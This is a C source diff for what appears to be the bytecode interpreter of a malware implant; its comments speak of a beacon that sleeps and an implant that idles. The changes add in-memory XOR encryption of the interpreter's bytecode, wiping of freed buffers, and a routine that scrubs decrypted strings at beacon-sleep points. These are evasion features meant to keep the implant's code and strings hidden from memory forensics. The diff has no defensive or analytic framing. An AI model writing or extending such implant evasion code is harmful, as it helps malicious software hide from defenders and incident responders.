@@ -41,6 +41,29 @@ void _bc_str_seal(BcString* s) {
     s->sealed = 1;
 }
 
+void _bc_wipe_free(void* p, size_t n) {
+    if (!p) return;
+    volatile unsigned char* v = (volatile unsigned char*)p;
+    while (n--) *v++ = 0;
+    free(p);
+}
+
+void _bc_code_seal(Bytecode* bc) {
+    if (!bc || !bc->code || bc->code_sealed) return;
+    if (!g_sealkey_ready) _bc_strings_init_key();
+    for (uint32_t i = 0; i < bc->code_size; i++)
+        bc->code[i] ^= seal_keystream(i);
+    bc->code_sealed = 1;
+}
+
+void _bc_code_unseal(Bytecode* bc) {
+    if (!bc || !bc->code) return;
+    if (!bc->code_sealed) return;
+    for (uint32_t i = 0; i < bc->code_size; i++)
+        bc->code[i] ^= seal_keystream(i);
+    bc->code_sealed = 0;
+}
+
 /* ===== Strings ===== */
 
 static BcString* str_new_len(const char* s, size_t len) {
@@ -63,6 +86,7 @@ static void str_incref(BcString* s){
 static void str_decref(BcString* s){
     if (!s) return;
     if (--s->refcount <= 0){
+        if (s->data) memset(s->data, 0, s->cap); /* never leave freed plaintext behind */
         free(s->data);
         free(s);
     }
@@ -99,32 +123,42 @@ size_t _bc_str_len(const BcString* s){ return s ? s->len : 0; }
 
 /* Decryption scratch ring: each _bc_str_cstr call gets its own slot, so
    several strings can be live in one expression (printf("%s %s", a, b)).
-   Slots are wiped just before reuse; leftover plaintext lives only until
-   the ring wraps. The VM is single-threaded, so no locking is needed. */
+   Slots are wiped just before reuse and at quiescent points; leftover
+   plaintext lives only until the beacon sleeps or the ring wraps. The VM
+   is single-threaded, so no locking is needed. */
 #define STR_RING 24
+
+static char* g_ring_buf[STR_RING];
+static size_t g_ring_cap[STR_RING];
+static unsigned g_ring_i;
 
 const char* _bc_str_cstr(const BcString* s){
     if (!s) return "";
     if (!s->sealed) return s->data;
     if (!g_sealkey_ready) _bc_strings_init_key();
-    static char* ring_buf[STR_RING];
-    static size_t ring_cap[STR_RING];
-    static unsigned ring_i;
-    unsigned slot = ring_i++ % STR_RING;
+    unsigned slot = g_ring_i++ % STR_RING;
     size_t need = s->len + 1;
-    if (ring_cap[slot] < need) {
+    if (g_ring_cap[slot] < need) {
         size_t ncap = need < 64 ? 64 : need;
-        char* nb = (char*)realloc(ring_buf[slot], ncap);
+        char* nb = (char*)realloc(g_ring_buf[slot], ncap);
         if (!nb) return "";
-        ring_buf[slot] = nb;
-        ring_cap[slot] = ncap;
+        g_ring_buf[slot] = nb;
+        g_ring_cap[slot] = ncap;
     }
-    char* out = ring_buf[slot];
-    memset(out, 0, ring_cap[slot]); /* wipe previous plaintext */
+    char* out = g_ring_buf[slot];
+    memset(out, 0, g_ring_cap[slot]); /* wipe previous plaintext */
     const char* d = s->data;
     for (size_t i = 0; i < s->len; i++) out[i] = d[i] ^ seal_keystream(i);
     out[s->len] = '\0';
     return out;
+}
+
+void _bc_strings_ring_wipe(void) {
+    /* Quiescent point (beacon sleep / poll wait): recent decryptions must
+       not stay in the heap as cleartext while the implant idles. */
+    for (unsigned i = 0; i < STR_RING; i++) {
+        if (g_ring_buf[i]) memset(g_ring_buf[i], 0, g_ring_cap[i]);
+    }
 }
 
 /* ===== Bytes ===== */
@@ -148,6 +182,7 @@ static void bytes_incref(BcBytes* b){
 static void bytes_decref(BcBytes* b){
     if (!b) return;
     if (--b->refcount <= 0){
+        if (b->data) memset(b->data, 0, b->cap);
         free(b->data);
         free(b);
     }
